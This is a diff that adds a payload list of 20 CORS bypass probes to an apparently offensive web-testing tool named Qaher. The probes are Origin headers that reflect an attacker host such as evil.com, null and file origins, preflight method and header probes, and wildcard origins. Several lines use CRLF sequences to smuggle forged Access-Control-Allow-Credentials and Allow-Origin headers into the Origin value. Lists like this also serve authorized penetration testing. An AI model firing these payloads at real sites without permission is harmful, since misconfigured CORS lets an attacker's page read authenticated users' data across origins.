@@ -1,0 +1,38 @@
+# ======================================================
+# CORS Bypass Payloads - Cross-Origin Resource Sharing Testing
+# Description: Origin reflection, null origin, preflight bypass, wildcard, credential abuse
+# Count: 20 payloads
+# Usage: qaher -target URL -payload payloads/cors_bypass.txt -type cors
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|attack|header|severity
+
+# ========== Origin Reflection (5) ==========
+Origin: https://evil.com|reflection|basic|critical
+Origin: https://target.com.evil.com|reflection|subdomain_trick|critical
+Origin: https://evil.com/target.com|reflection|path_trick|critical
+Origin: https://evil.com@target.com|reflection|at_sign|critical
+Origin: evil.com|reflection|no_protocol|high
+
+# ========== Null Origin (3) ==========
+Origin: null|null_origin|null_value|critical
+Origin: file://|null_origin|file_protocol|high
+Origin: data://|null_origin|data_protocol|high
+
+# ========== Preflight Bypass (4) ==========
+Access-Control-Request-Method: PUT|preflight|method|high
+Access-Control-Request-Headers: X-Custom-Header|preflight|custom_header|high
+Access-Control-Request-Headers: Authorization|preflight|auth_header|high
+Access-Control-Request-Method: CONNECT|preflight|connect_method|high
+
+# ========== Credential Abuse (4) ==========
+Origin: https://evil.com\r\nAccess-Control-Allow-Credentials: true|credentials|injection|critical
+Origin: https://evil.com\r\nAccess-Control-Allow-Origin: *|credentials|wildcard_inject|critical
+Origin: https://evil.com\r\nAccess-Control-Allow-Origin: null|credentials|null_inject|critical
+Origin: https://evil.com\r\nAccess-Control-Allow-Origin: https://evil.com|credentials|reflection_inject|critical
+
+# ========== Wildcard Abuse (4) ==========
+Origin: *|wildcard|asterisk|critical
+Origin: https://*.target.com|wildcard|subdomain_pattern|high
+Origin: https://*target.com|wildcard|prefix_wildcard|high
+Origin: http://*.target.com|wildcard|http_subdomain|high
